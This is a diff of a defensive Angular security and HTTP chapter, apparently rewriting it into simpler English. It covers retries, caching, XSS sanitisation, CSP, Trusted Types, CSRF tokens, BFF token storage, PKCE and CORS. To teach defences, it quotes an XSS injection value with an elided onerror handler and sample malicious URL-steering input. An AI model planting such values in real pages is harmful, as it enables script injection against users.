+1. **Retry only what is safe to repeat.** `GET`, `HEAD` and `OPTIONS` are *idempotent*: doing them twice equals doing them once. `POST /api/orders` is not. A write that must be retried needs an **idempotency key** so that the server can remove duplicates ([Messaging Chapter 2](#messaging-delivery)).
+2. **Retry only failures that may succeed next time**: status `0`, `408`, `429`, `502`, `503`, `504` and timeouts. A `400` fails every time, and a `500` is usually a bug.
+3. **Wait longer each time, with jitter**: choose a *random* delay up to a growing limit. Without jitter, ten thousand phones that failed together retry in the same millisecond, which is called the **thundering herd**. Respect `Retry-After`.
+4. **Retry in one layer only.** Three layers that each try three times turn one tap into 27 calls ([Services Chapter 5](#services-resilience), [System Design: resilience](#sd-resilience)).
 
 ```text
 attempt 1  x 503       -> wait 0..300 ms
@@ -325,7 +368,7 @@ attempt 2  x status 0  -> wait 0..600 ms
 attempt 3  ok
 ```
 
-The same rules as the decision QuickCart's retry interceptor makes on every failure:
+These are the same rules, as the decision that QuickCart's retry interceptor makes on every failure:
 
 ```mermaid
 flowchart TB
@@ -340,55 +383,65 @@ flowchart TB
   r1 -->|"fails again"| q2
 ```
 
-In the APAC pilot, two retries with full jitter cut user-visible failures on budget phones from **7%** to about **0.4%**. The same interceptor adds a **timeout** per attempt with the RxJS `timeout` operator, because a hung request is worse than a failed one. (Recent versions also accept a `timeout` request option; check the API for yours.)
+In the APAC test group, two retries with full jitter reduced visible failures on cheap phones from **7%** to about **0.4%**. The same interceptor adds a **timeout** for each try with the RxJS `timeout` operator, because a request that hangs is worse than one that fails. (Recent versions also accept a `timeout` option on the request; check the API for yours.)
 
-**A worked example: why 0.4% and not 0.03%.** If every attempt failed independently with a 7% chance, three attempts would all fail only 0.07 × 0.07 × 0.07 ≈ 0.03% of the time. QuickCart measured about **0.4%**, more than ten times worse. The difference is that failures **cluster**: when Asha's train enters a tunnel, the first attempt and both retries, all within about a second, fail together. Retries rescue blips; they can't rescue a tunnel. That's why the product page also shows a "Try again" button instead of retrying forever.
+**A worked example: why 0.4% and not 0.03%.** Suppose every try failed by itself with a 7% chance. Then three tries would all fail only this often:
 
-> **Boundary check:** client retries multiply load exactly when the server can least afford it. With two retries, an outage turns every shopper's request into three, so server-side retry budgets and rate limits still matter ([Design Patterns: retry with backoff and jitter](#dp-resilience/h-pattern-retry-with-exponential-backoff-and-jitter)). And a retry never makes an unsafe write safe.
+0.07 × 0.07 × 0.07 ≈ 0.03% of the time.
 
-**Edge cases and exceptions:**
+QuickCart measured about **0.4%**, more than ten times worse. The reason is that failures **come in groups**. When Asha's train goes into a tunnel, the first try and both retries, all within about a second, fail together. Retries help with short problems, not with a tunnel. That is why the product page also shows a "Try again" button and does not retry for ever.
 
-- **Status `0` isn't always the network.** A CORS rejection, an ad blocker or a mixed-content block also surface as status `0`, and retrying them just wastes three attempts.
-- **A long `Retry-After`.** If the server says "come back in 120 seconds", a user-facing call shouldn't come back after 5. QuickCart's interceptor gives up instead of retrying early, and the error interceptor shows its usual toast with a reference.
-- **Writes that must survive a dropped connection,** like placing an order, need an idempotency key and a server that remembers it ([Services: how an idempotency key works](#services-resilience/h-how-an-idempotency-key-works)), then a deliberate retry at the call site, not in this interceptor.
+> **Limits:** retries in the browser add load exactly when the server can least handle it. With two retries, an outage turns every shopper's request into three. So the server still needs its own retry limits and rate limits ([Design Patterns: retry with backoff and jitter](#dp-resilience/h-pattern-retry-with-exponential-backoff-and-jitter)). And a retry never makes an unsafe write safe.
 
-> **Watch out!** `HttpClient` emits a "sent" event before the response, so `timeout(10_000)` measures *inactivity* between events, not total time. For JSON calls that's the same thing; for long downloads, each progress event resets the clock.
+**Special cases:**
+
+- **Status `0` is not always the network.** A CORS rejection, an ad blocker or blocked mixed content also appear as status `0`. Retrying them just wastes three tries.
+- **A long `Retry-After`.** If the server says "come back in 120 seconds", a call that a user is waiting for should not come back after 5. QuickCart's interceptor gives up and does not retry early, and the error interceptor shows its usual message with a reference.
+- **Writes that must survive a dropped connection,** like placing an order, need an idempotency key and a server that remembers it ([Services: how an idempotency key works](#services-resilience/h-how-an-idempotency-key-works)). Then retry on purpose where you make the call, not in this interceptor.
+
+> **Watch out!** `HttpClient` sends a "sent" event before the response. So `timeout(10_000)` measures the *quiet time* between events, not the total time. For JSON calls, these are the same. For long downloads, each progress event starts the clock again.
 
 ### Caching, and the SSR transfer cache
 
-When five widgets ask for the same category list within a second, you need one call, not five. QuickCart's **caching interceptor** keeps successful `GET`s for a short TTL and shares *in-flight* requests. It's **opt-in per request** via a `CACHE_TTL_MS` token, and a successful write clears cached reads in the same resource family. Don't cache checkout prices or stock (stale is wrong), personal data on shared machines (Gopal, an operations manager, runs Admin on a shared warehouse PC ten hours a day, so clear on sign-out), or responses that vary by a header the key ignores, such as `Accept-Language`. For anything else, HTTP caching with `Cache-Control` and `ETag` is free and shared across tabs ([System Design: caching](#sd-caching)).
+When five widgets ask for the same category list within a second, you need one call, not five. QuickCart's **caching interceptor** keeps successful `GET`s for a short time (TTL, time to live) and shares requests that are *still running*. It is **turned on for each request** with a `CACHE_TTL_MS` token. A successful write deletes the saved reads of the same resource group. Do not cache:
 
-**A worked example.** On a category page, five widgets ask for `/api/catalog/categories` within one second. The first request goes to the network, the next four join it in flight, and for 30 seconds memory answers. When an admin renames a category with a `PATCH` to `/api/catalog/categories/42`, its success clears every cached `/api/catalog...` read.
+- checkout prices or stock (old data is wrong);
+- personal data on shared machines (Gopal, an operations manager, runs Admin on a shared warehouse PC ten hours a day, so delete it on sign-out);
+- responses that differ by a header that the cache key ignores, such as `Accept-Language`.
 
-**Edge cases and exceptions:**
+For everything else, HTTP caching with `Cache-Control` and `ETag` is free and shared across tabs ([System Design: caching](#sd-caching)).
 
-- **A read that lands after a write.** A `GET` already in flight when the `PATCH` succeeds can finish afterwards and store the old data for another 30 seconds. For data where that matters, keep a version counter per family and refuse to store a response that started before the last invalidation.
-- **Memory on long sessions.** Gopal's Admin tab stays open for ten hours, which is why `HttpCache` caps its entries at 200 and evicts the oldest.
+**A worked example.** On a category page, five widgets ask for `/api/catalog/categories` within one second. The first request goes to the network, the next four wait for it, and for 30 seconds memory answers. When an admin renames a category with a `PATCH` to `/api/catalog/categories/42`, its success deletes every saved `/api/catalog...` read.
 
-> **Boundary check:** this cache lives in one tab's memory. It doesn't survive a reload, isn't shared across tabs and is no substitute for HTTP caching or a CDN. It exists to stop one page asking the same question five times.
+**Special cases:**
 
-When the server renders a product page ([Chapter 12](#ng-ssr)) it calls the product API, and without help the browser would call it again while hydrating. The **HTTP transfer cache**, part of `provideClientHydration()` and tuned with `withHttpTransferCacheOptions(...)`, embeds server responses in the HTML and answers the browser's identical requests from them. By default it caches `GET` and `HEAD` and skips requests with an `Authorization` header; a single request can opt out with `transferCache: false`.
+- **A read that finishes after a write.** A `GET` that is already running when the `PATCH` succeeds can finish later and store the old data for another 30 seconds. Where this matters, keep a version number for each group. Refuse to store a response that started before the last delete.
+- **Memory in long sessions.** Gopal's Admin tab stays open for ten hours. That is why `HttpCache` keeps at most 200 entries and removes the oldest.
 
-> **Watch out!** The transfer cache puts response bodies *inside your HTML*. If Azure Front Door caches that HTML, every visitor gets the same data. Filter `/api/me` and `/api/cart` out on any page a CDN might cache.
+> **Limits:** this cache lives in the memory of one tab. It does not survive a reload, is not shared across tabs and does not replace HTTP caching or a CDN. It exists to stop one page from asking the same question five times.
 
-For component-level reads, `httpResource` (stable async signals in v22) re-fetches when its signals change, cancels stale requests and exposes `value()`, `isLoading()`, `error()` and `reload()` ([Chapter 6](#ng-rxjs)). It uses `HttpClient`, so **every interceptor here still applies**. Use it for `GET`s; call `HttpClient` directly for writes.
+When the server draws a product page ([Chapter 12](#ng-ssr)), it calls the product API. Without help, the browser would call it again during hydration. The **HTTP transfer cache** is part of `provideClientHydration()` and is set with `withHttpTransferCacheOptions(...)`. It puts the server's responses inside the HTML and uses them to answer the browser's identical requests. By default it caches `GET` and `HEAD` and skips requests with an `Authorization` header. A single request can turn it off with `transferCache: false`.
+
+> **Watch out!** The transfer cache puts response data *inside your HTML*. If Azure Front Door (a CDN) caches that HTML, every visitor gets the same data. Filter out `/api/me` and `/api/cart` on any page that a CDN may cache.
+
+For reads inside a component, `httpResource` (stable in v22) loads again when its signals change, cancels old requests and gives `value()`, `isLoading()`, `error()` and `reload()` ([Chapter 6](#ng-rxjs)). It uses `HttpClient`, so **every interceptor here still applies**. Use it for `GET`s, and call `HttpClient` directly for writes.
 
 ### Angular's XSS shield: escaping and sanitisation
 
-**Cross-site scripting (XSS)** means an attacker's script runs on your page with your user's permissions. Angular's stance: **every value is untrusted until proven otherwise.** Interpolation always escapes, so `{{ description }}` shows `<img onerror=...>` as harmless text. Bindings to dangerous properties are sanitised by **security context**:
+**Cross-site scripting (XSS)** means an attacker's script runs on your page with your user's permissions. Angular's rule: **every value is untrusted until proven safe.** Interpolation (`{{ }}`) always escapes, so `{{ description }}` shows `<img onerror=...>` as harmless text. Values bound to dangerous properties are sanitised according to their **security context** (the kind of place they go):
 
 | Context | Example binding | What Angular does |
 |---|---|---|
 | **HTML** | `[innerHTML]` | Keeps safe markup; strips scripts, event handlers, `javascript:` URLs |
 | **Style** | `[style.background-image]` | Treated as CSS, the lowest-risk context in modern browsers |
 | **URL** | `[href]`, `[src]` on an `img` | Neutralises `javascript:` URLs with an `unsafe:` prefix |
-| **Resource URL** | `[src]` on an `iframe` or `script` | Can't be cleaned, so untrusted values are refused with an error |
+| **Resource URL** | `[src]` on an `iframe` or `script` | Cannot be cleaned, so untrusted values are refused with an error |
 
-Templates are code, so never build one from user input. And some APIs **go around Angular entirely**: `nativeElement.innerHTML = ...`, `Renderer2.setProperty(el, 'innerHTML', ...)`, `document.write`, and third-party widgets that do the same, which is exactly how the Admin hole happened.
+Templates are code, so never build one from user input. Some APIs **skip Angular completely**: `nativeElement.innerHTML = ...`, `Renderer2.setProperty(el, 'innerHTML', ...)`, `document.write`, and widgets from other companies that do the same. That is exactly how the Admin hole happened.
 
-**The everyday analogy:** a museum that lets visitors pin notes on a public board. Angular is the attendant who reads each note and removes anything that could act rather than just be read. The Admin preview widget was a side door where notes went straight onto the board.
+**The everyday example:** a museum lets visitors pin notes on a public board. Angular is the guard who reads each note and removes anything that could act and not just be read. The Admin preview widget was a side door where notes went straight onto the board.
 
-Here's the seller description from 16:30, through each path:
+This is the seller description from 16:30, through each path:
 
 | Path | What happens to `<img src="x" onerror="...">` | Result |
 |---|---|---|
@@ -396,48 +449,60 @@ Here's the seller description from 16:30, through each path:
 | `[innerHTML]="description"` | Sanitised: the `img` stays, `onerror` is removed | Safe |
 | The widget's `element.innerHTML = description` | Written raw; the browser runs `onerror` | The agent's session is used |
 
-**An exception worth knowing: stripped markup surprises sellers.** The sanitiser removes things it can't prove safe, including inline `style` attributes, and logs a warning in development. If sellers complain that colours disappear, give them a safe formatting option (Markdown, a fixed set of classes) rather than a bypass.
+**One exception to know: removed markup surprises sellers.** The sanitiser removes things that it cannot prove safe, including inline `style` attributes, and writes a warning in development. If sellers complain that colours disappear, give them a safe way to format (Markdown, or a fixed set of CSS classes), not a way around the sanitiser.
 
-> **Boundary check:** Angular's sanitiser protects values that flow through Angular bindings in the browser. It doesn't protect emails, PDFs, the mobile app, server-rendered strings you build by hand, or any DOM write that goes around Angular.
+> **Limits:** Angular's sanitiser protects values that go through Angular bindings in the browser. It does not protect emails, PDFs, the mobile app, strings you build by hand on the server, or any change to the page that skips Angular.
 
-> **Aha!** React's `dangerouslySetInnerHTML`, Vue's `v-html` and Svelte's `{@html}` insert HTML **without** sanitising. Angular's `[innerHTML]` sanitises by default, which is why newcomers from other frameworks sometimes reach for a bypass they don't need.
+> **Key idea:** React's `dangerouslySetInnerHTML`, Vue's `v-html` and Svelte's `{@html}` insert HTML **without** sanitising. Angular's `[innerHTML]` sanitises by default. So people who come from other frameworks sometimes switch it off when they do not need to.
 
 ### `DomSanitizer`, bypassing, and the server
 
-`DomSanitizer.sanitize(SecurityContext.HTML, value)` cleans a value as a binding would. The `bypassSecurityTrust...` family is different: it wraps a value in a "trust me" marker and **Angular stops checking it everywhere downstream**. It's a signed permission slip, and for user content you've signed it for an attacker ([Chapter 3](#ng-directives-pipes)). QuickCart's rules: never bypass user content; bypass only values *you* built from validated parts, in one small reviewed function; and flag `bypassSecurityTrust` with an ESLint `no-restricted-syntax` rule.
+`DomSanitizer.sanitize(SecurityContext.HTML, value)` cleans a value as a binding would. The `bypassSecurityTrust...` methods are different. They wrap a value in a "trust me" label, and **Angular stops checking it everywhere after that**. It is a signed permission paper, and for user content, you have signed it for an attacker ([Chapter 3](#ng-directives-pipes)). QuickCart's rules:
 
-Angular only protects Angular. The seller description also feeds emails, the mobile app and a partner feed, so Vivek's API sanitises it **when it's saved**, with an allow-list sanitiser (for .NET, a library such as HtmlSanitizer; evaluate it for your needs). New features accept Markdown instead of HTML. Two independent layers mean one mistake isn't a breach.
+- never switch off the check for user content;
+- do it only for values *you* built from checked parts, in one small reviewed function;
+- use an ESLint `no-restricted-syntax` rule to flag `bypassSecurityTrust`.
 
-> **Mini-challenge:** Sellers can now attach a product video. A pull request adds: `this.url = sanitizer.bypassSecurityTrustResourceUrl('https://www.youtube-nocookie.com/embed/' + seller.videoId)`. The base URL is hard-coded. Is it safe?
+Angular only protects Angular. The seller description is also used in emails, the mobile app and a data feed to partners. So Vivek's API cleans it **when it is saved**, with an allow-list sanitiser (only listed tags pass; for .NET, a library such as HtmlSanitizer; check that it fits your needs). New features accept Markdown instead of HTML. With two separate layers, one mistake does not become a data breach.
+
+> **Small test:** Sellers can now attach a product video. A pull request adds: `this.url = sanitizer.bypassSecurityTrustResourceUrl('https://www.youtube-nocookie.com/embed/' + seller.videoId)`. The first part of the URL is fixed. Is it safe?
 
 <details><summary>Answer</summary>
 
-Not yet. `videoId` is seller input, so a value like `x?autoplay=1&...` or one containing `/../` can steer the iframe somewhere you didn't intend on that host, and the bypass tells Angular to stop checking. Validate first: accept only IDs matching a strict pattern (for example `^[A-Za-z0-9_-]{11}$`), reject everything else, and build the URL in one small reviewed function that the lint rule allows. The bypass is acceptable only after the value is reduced to parts you control.
+Not yet. `videoId` is input from the seller. A value like `x?autoplay=1&...` or one with `/../` can point the video frame somewhere else on that host, and the bypass tells Angular to stop checking. Check first: accept only IDs that match a strict pattern (for example `^[A-Za-z0-9_-]{11}$`) and reject everything else. Build the URL in one small reviewed function that the lint rule allows. The bypass is only acceptable after the value is limited to parts you control.
 
 </details>
 
 ### Content Security Policy and Trusted Types
 
-A **Content Security Policy (CSP)** header is a guest list: it tells the browser which scripts, styles and connections the page may use, so an injected `<script>` simply doesn't run.
+A **Content Security Policy (CSP)** header is like a guest list. It tells the browser which scripts, styles and connections the page may use, so an injected `<script>` simply does not run.
 
 ```plaintext
 Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-R4nd0m'; style-src 'self' 'nonce-R4nd0m';
   img-src 'self' https://images.quickcart.example; object-src 'none'; base-uri 'self'; frame-ancestors 'none'
 ```
 
-A **nonce** is a random value, fresh per response, marking inline scripts and styles you put there. Angular injects component styles at runtime, so it needs the nonce: put an `ngCspNonce` attribute on the root element in `index.html` (filled in by the server), or provide the `CSP_NONCE` token. The **SSR Storefront** can do this per response. The **static Admin** on Azure Static Web Apps serves identical HTML to everyone, so it uses **hashes** of known inline scripts; recent CLI versions can generate them with an `autoCsp` option under `security` in `angular.json` (check the Security guide), and the header goes in `globalHeaders` in `staticwebapp.config.json`. Many static SPAs accept `style-src 'unsafe-inline'`, since injected styles are far less dangerous than scripts.
+A **nonce** is a random value, new for each response, that marks the inline scripts and styles that you put there. Angular adds component styles while the app runs, so it needs the nonce. Put an `ngCspNonce` attribute on the root element in `index.html` (the server fills it in), or provide the `CSP_NONCE` token.
 
-**Trusted Types** goes further: the browser refuses *any* plain string in a dangerous sink (`innerHTML`, `script.src`, `eval`) unless it came from a named, approved **policy**. That would have stopped the Admin widget dead. Angular ships its own policies: enable them with `require-trusted-types-for 'script'; trusted-types angular angular#bundler`. A genuine bypass also needs `angular#unsafe-bypass`, so the header documents that you bypass. Check the Security guide for current policy names.
+- The **server-rendered Storefront** can do this for each response.
+- The **static Admin** on Azure Static Web Apps sends the same HTML to everyone. So it uses **hashes** (fingerprints) of the known inline scripts. Recent CLI versions can create them with an `autoCsp` option under `security` in `angular.json` (check the Security guide), and the header goes in `globalHeaders` in `staticwebapp.config.json`.
 
-**An exception worth knowing: a nonce in a cached page.** A nonce only works if it's unpredictable per response. If Front Door caches a server-rendered product page, every visitor gets the same nonce until the cache expires. For cacheable public pages, prefer hashes, or accept the weaker guarantee knowingly and keep those pages free of user HTML.
+Many static single-page apps accept `style-src 'unsafe-inline'`, because injected styles are much less dangerous than scripts.
 
-> **Boundary check:** CSP and Trusted Types are the seat belt, not the brakes. They limit what an injected script can do; they don't remove the injection. The sanitiser, the server-side clean-up and the lint rule still have to work.
+**Trusted Types** goes further. The browser refuses *any* plain string in a dangerous place (`innerHTML`, `script.src`, `eval`) unless it came from a named, approved **policy**. That would have completely stopped the Admin widget problem. Angular includes its own policies. Turn them on with `require-trusted-types-for 'script'; trusted-types angular angular#bundler`. A real bypass also needs `angular#unsafe-bypass`, so the header shows that you bypass. Check the Security guide for the current policy names.
 
-> **Try this yourself:** Ship every new policy as `Content-Security-Policy-Report-Only` first. Violations are reported, not blocked, so you find the forgotten analytics tag *before* it breaks production.
+**One exception to know: a nonce in a cached page.** A nonce only works if nobody can guess it, and it is new for each response. If Front Door caches a server-rendered product page, every visitor gets the same nonce until the cache expires. For public pages that can be cached, use hashes. Or accept the weaker protection on purpose and keep user HTML off those pages.
+
+> **Limits:** CSP and Trusted Types are a second protection, like a seat belt and not the brakes. They limit what an injected script can do; they do not remove the injection. The sanitiser, the server cleaning and the lint rule must still work.
+
+> **Try this yourself:** Release every new policy as `Content-Security-Policy-Report-Only` first. Problems are reported and not blocked. So you find the forgotten analytics tag *before* it breaks production.
 
 ### CSRF and XSRF tokens: the secret handshake
 
-Admin authenticates with a **session cookie**, and browsers attach cookies automatically, *even when another site triggers the request*. That's **cross-site request forgery (CSRF)**, which Angular calls XSRF. Two layers stop it. **`SameSite=Lax` or `Strict`** cookies aren't sent on most cross-site requests (the pentest only worked because of `SameSite=None`). And an **anti-forgery token**: the server sets a readable `XSRF-TOKEN` cookie, and Angular's built-in XSRF interceptor copies it into an `X-XSRF-TOKEN` header. An attacker's page can make the browser *send* cookies but can't *read* them, so it can't produce the header.
+Admin logs in with a **session cookie**, and browsers attach cookies by themselves, *even when another site starts the request*. This is **cross-site request forgery (CSRF)**, which Angular calls XSRF. Two layers stop it:
+
+- **`SameSite=Lax` or `Strict`** cookies are not sent on most requests from other sites (the security test only worked because of `SameSite=None`).
+- An **anti-forgery token**: the server sets an `XSRF-TOKEN` cookie that JavaScript can read, and Angular's built-in XSRF interceptor copies it into an `X-XSRF-TOKEN` header. An attacker's page can make the browser *send* cookies but cannot *read* them, so it cannot create the header.
 
 ```mermaid
 sequenceDiagram
@@ -452,21 +517,21 @@ sequenceDiagram
   BFF-->>AG: 200 refund accepted
 ```
 
-Configure it with `withXsrfConfiguration({ cookieName, headerName })`. The defaults, `XSRF-TOKEN` and `X-XSRF-TOKEN`, match ASP.NET Core's documented SPA setup. By default Angular adds the header **only to mutating requests (such as `POST`) to relative URLs**, never to `GET`/`HEAD` or absolute URLs, which is one more reason to keep Admin's API same-origin. And `HttpClient` only does the client half: **the server must issue the cookie and validate the header.**
+Set it up with `withXsrfConfiguration({ cookieName, headerName })`. The defaults, `XSRF-TOKEN` and `X-XSRF-TOKEN`, match the single-page app setup described in the ASP.NET Core documents. By default, Angular adds the header **only to requests that change data (such as `POST`) to relative URLs**, never to `GET`/`HEAD` or full URLs. That is one more reason to keep Admin's API on the same origin. Also, `HttpClient` only does the browser half: **the server must send the cookie and check the header.**
 
-**Edge cases and exceptions:**
+**Special cases:**
 
-- **`SameSite=Lax` still sends cookies on top-level `GET` navigations.** So a `GET` that changes state (an old `GET /api/refunds/approve?id=...`) is still forgeable. Never mutate on `GET`.
-- **Same-site isn't same-origin.** `blog.quickcart.example` is the same *site* as `admin.quickcart.example`, so SameSite doesn't stop a compromised subdomain. The XSRF token does.
-- **Absolute URLs skip the header.** If someone points Admin at `https://admin-api.quickcart.example/...`, Angular stops adding `X-XSRF-TOKEN` and every write fails, or, worse, someone "fixes" it by disabling validation. Keep Admin's API relative, behind the BFF.
+- **`SameSite=Lax` still sends cookies when the whole page moves with a `GET`.** So a `GET` that changes data (an old `GET /api/refunds/approve?id=...`) can still be forged. Never change data on `GET`.
+- **Same-site is not same-origin.** `blog.quickcart.example` is the same *site* as `admin.quickcart.example`, so SameSite does not stop a hacked subdomain. The XSRF token does.
+- **Full URLs skip the header.** If someone points Admin at `https://admin-api.quickcart.example/...`, Angular stops adding `X-XSRF-TOKEN` and every write fails. Worse, someone may "fix" it by turning the check off. Keep Admin's API URLs relative, behind the BFF.
 
-> **Boundary check:** XSRF tokens matter only for cookie-authenticated requests. An API that accepts only a bearer token in the `Authorization` header isn't exposed to classic CSRF, because a forged form can't add that header.
+> **Limits:** XSRF tokens only matter for requests that log in with cookies. An API that accepts only a token in the `Authorization` header is not open to classic CSRF, because a forged form cannot add that header.
 
-> **Watch out!** XSS defeats CSRF protection: a script on your origin can read `XSRF-TOKEN` and send the header itself. Fix XSS first.
+> **Watch out!** XSS beats CSRF protection: a script on your own origin can read `XSRF-TOKEN` and send the header itself. Fix XSS first.
 
 ### Where tokens should live, and the BFF
 
-A token is a bearer instrument: **whoever holds it is you**. So "where do we store it?" means "who could steal it?"
+A token works for whoever holds it: **whoever holds it is you**. So "where do we store it?" means "who could steal it?"
 
 | Storage | Readable by injected script? | Survives reload? | CSRF risk? | Verdict |
 |---|---|---|---|---|
@@ -475,7 +540,7 @@ A token is a bearer instrument: **whoever holds it is you**. So "where do we sto
 | Memory (a signal) | Only while the page is compromised | No | No | Fine for short-lived access tokens. |
 | `HttpOnly`, `Secure`, `SameSite` cookie | **No** | Yes | Yes: add SameSite and XSRF | Best, as a BFF session ID. |
 
-That last row is the **Backend for Frontend (BFF)** from the [gateways chapter](#services-gateways), now the recommended default for browser apps; the IETF's guidance on OAuth for browser-based apps ranks it most secure:
+The last row is the **Backend for Frontend (BFF)** from the [gateways chapter](#services-gateways). It is now the recommended default for browser apps. The IETF (internet standards group) guidance on OAuth for browser apps ranks it as the most secure:
 
 ```mermaid
 flowchart LR
@@ -493,17 +558,26 @@ flowchart LR
   BFF -->|"Bearer access token"| CAT["Catalog API"]
 ```
 
-The browser holds only an opaque cookie; the BFF signs in, keeps tokens and attaches them when proxying. Because it serves the app from the same origin, there's no CORS and XSRF works out of the box. QuickCart's plan: **Admin** moves to a BFF now. **The Storefront** gets single-flight refresh tonight (access token in memory, refresh token in an `HttpOnly` cookie scoped to `/auth`) and a full BFF next quarter.
+The browser holds only a cookie with no readable information. The BFF signs in, keeps the tokens and adds them when it passes requests on. It serves the app from the same origin, so there is no CORS and XSRF works with no extra setup. QuickCart's plan:
 
-**The everyday analogy:** a hotel safe at reception. You don't carry your passport around the city; you carry a room key that's useless outside the hotel. Where the analogy breaks: anyone already inside your room (an XSS on your origin) can still ask reception for things in your name. The 16:30 payload did exactly that.
+- **Admin** moves to a BFF now.
+- **The Storefront** gets single-flight refresh tonight (access token in memory, refresh token in an `HttpOnly` cookie limited to `/auth`) and a full BFF next quarter.
 
-> **Boundary check:** a BFF makes tokens unstealable from the browser; it doesn't make the browser trustworthy. Injected script can still call the BFF as the user for as long as the page is open. It also puts the BFF on every request's critical path, so it needs the health checks and on-call of any API.
+**The everyday example:** a safe at a hotel reception. You do not carry your passport around the city. You carry a room key that is useless outside the hotel. The example is not perfect: anyone already inside your room (an XSS on your origin) can still ask reception for things in your name. The 16:30 attack did exactly that.
 
-**An exception worth knowing:** Server-Sent Events and WebSockets also need the session cookie and an origin check, and a proxy that only handles plain request and response will drop them.
+> **Limits:** with a BFF, tokens cannot be stolen from the browser. But it does not make the browser trustworthy. Injected script can still call the BFF as the user while the page is open. The BFF is also in the path of every request, so it needs the health checks and on-call support of any API.
+
+**One exception to know:** Server-Sent Events and WebSockets also need the session cookie and an origin check. A proxy that only handles normal request and response will drop them.
 
 ### OIDC, PKCE, MSAL, CORS and the supply chain
 
-Browser sign-in should use OpenID Connect's **authorization code flow with PKCE** (RFC 7636), which works like a coat check with a secret: the app sends only the hash of a secret it invented, gets back a short-lived code, and must present code *plus secret* to get tokens, so a stolen code is useless. Here's the coat check step by step:
+Browser sign-in should use OpenID Connect's **authorization code flow with PKCE** (RFC 7636). It works like a coat check with a secret:
+
+1. The app creates a secret and sends only its hash (fingerprint).
+2. It gets back a short-lived code.
+3. It must show the code *and the secret* to get tokens. So a stolen code is useless.
+
+Here is this flow step by step:
 
 ```mermaid
 sequenceDiagram
@@ -518,29 +592,35 @@ sequenceDiagram
   Note over CL,EN: a stolen code alone fails the comparison
 ```
 
-The old implicit flow is deprecated by RFC 9700. When there's truly no server for a BFF, **MSAL Angular** (`@azure/msal-angular` with `@azure/msal-browser`) is Microsoft's supported way to sign in with **Microsoft Entra ID**. It provides `MsalGuard` and a *class-based* `MsalInterceptor` registered via `withInterceptorsFromDi()`. Check its docs for the version that supports your Angular major.
+RFC 9700 deprecates the old implicit flow. When there really is no server for a BFF, **MSAL Angular** (`@azure/msal-angular` with `@azure/msal-browser`) is Microsoft's supported way to sign in with **Microsoft Entra ID**. It gives `MsalGuard` and a *class-based* `MsalInterceptor`, registered with `withInterceptorsFromDi()`. Check its docs for the version that supports your Angular major version.
 
-**CORS** is how a server opts in to letting another origin read its responses. JSON bodies, `Authorization` and custom headers like `traceparent` trigger an `OPTIONS` **preflight**. With cookies, the server must name the exact origin and send `Access-Control-Allow-Credentials: true`. CORS protects *browsers*, not servers (`curl` ignores it), and the easiest policy is none: a same-origin BFF.
+**CORS** is how a server allows another origin to read its responses. JSON bodies, `Authorization` and custom headers like `traceparent` cause an `OPTIONS` **preflight** (a check request first). With cookies, the server must name the exact origin and send `Access-Control-Allow-Credentials: true`. CORS protects *browsers*, not servers (`curl` ignores it). The easiest rule is to need none: a BFF on the same origin.
 
-> **Watch out!** The most dangerous CORS bug is a server that copies whatever `Origin` arrives into `Access-Control-Allow-Origin` and also allows credentials. That lets *any* website read signed-in responses. Allow a fixed list of origins, never a reflected one.
+> **Watch out!** The most dangerous CORS bug is a server that copies whatever `Origin` arrives into `Access-Control-Allow-Origin` and also allows cookies. Then *any* website can read responses for a signed-in user. Allow a fixed list of origins, never a copied one.
 
-Finally, the **supply chain**. Popular npm packages have shipped malicious code before: in 2018 after a package changed hands and its new owner added a malicious dependency, and in 2025 after a maintainer was phished. So commit the lockfile, install with `npm ci`, run `npm audit` in CI, review dependency PRs like code, keep Angular current with `ng update` (v20 left LTS in November 2026), and pin any CDN script with Subresource Integrity.
+Finally, the **supply chain** (the code that you take from others). Popular npm packages have delivered harmful code before: in 2018, after a package changed owner and the new owner added a harmful dependency, and in 2025, after a maintainer was tricked by a phishing email. So:
 
-> **Boundary check:** PKCE protects the authorisation **code** on its way back to the app. It does nothing against script already running on your page, which can simply use the tokens the app receives. That's the gap the BFF closes.
+- commit the lockfile and install with `npm ci`;
+- run `npm audit` in CI;
+- review dependency pull requests like code;
+- keep Angular up to date with `ng update` (v20 left long-term support in November 2026);
+- lock any script from a CDN with Subresource Integrity (a check of its fingerprint).
+
+> **Limits:** PKCE protects the authorisation **code** on its way back to the app. It does nothing against a script that already runs on your page, which can simply use the tokens that the app receives. The BFF closes this gap.
 
 ## Modern vs legacy, and the trade-offs
 
 | Concept | Why | When to use | When NOT to use | Pros | Cons |
 |---|---|---|---|---|---|
-| **Functional interceptors** | One place for cross-cutting policy | Auth, correlation, errors, retries, caching | Endpoint-specific rules; DTO mapping | Tiny; order visible in one array | Order bugs are silent |
+| **Functional interceptors** | One place for rules that apply to all requests | Auth, tracking, errors, retries, caching | Rules for one endpoint; converting data objects | Tiny; the order is visible in one array | Order bugs are silent |
 | **Fetch backend** | Native in browser and Node | Almost always | Upload progress: `withXhr()` | No XHR emulation in SSR | No upload progress |
-| **`HttpContextToken`** | Typed per-request flags | Opting in or out of interceptor behaviour | Data the server needs | Never sent over the wire | Invisible unless well named |
-| **Single-flight refresh** | One refresh for N 401s | SPAs holding access tokens | Behind a BFF | Ends storms and forced logouts | Subtle edge cases |
-| **Retry with jitter** | Survive flaky networks | Idempotent reads, transient failures | Writes without idempotency keys | Big win on mobile | Multiplies load if layered |
-| **Interceptor cache** | De-duplicate reads | Catalogue data read by many widgets | Checkout prices, personal data | Instant repeats | Staleness, invalidation |
-| **Transfer cache** | No double fetch after SSR | Public SSR pages | Personal data on CDN-cached pages | Faster hydration | Larger HTML |
+| **`HttpContextToken`** | Typed settings for one request | Turning interceptor behaviour on or off | Data that the server needs | Never sent over the network | Hard to see unless named well |
+| **Single-flight refresh** | One refresh for N 401s | Single-page apps that hold access tokens | Behind a BFF | Ends storms and forced logouts | Small hidden special cases |
+| **Retry with jitter** | Survive weak networks | Idempotent reads, temporary failures | Writes without idempotency keys | Big gain on mobile | Multiplies load if done in several layers |
+| **Interceptor cache** | Remove repeated reads | Catalogue data that many widgets read | Checkout prices, personal data | Instant repeats | Old data, clearing it |
+| **Transfer cache** | No second load after server rendering | Public server-rendered pages | Personal data on pages cached by a CDN | Faster hydration | Larger HTML |
 | **Sanitiser, no bypass** | Stops script in bound HTML | Always | Never switch it off | Automatic | Strips some markup |
-| **CSP + Trusted Types** | Block injected script and sinks | Every production app | Never too early: start report-only | Catch what slips through | Third-party friction |
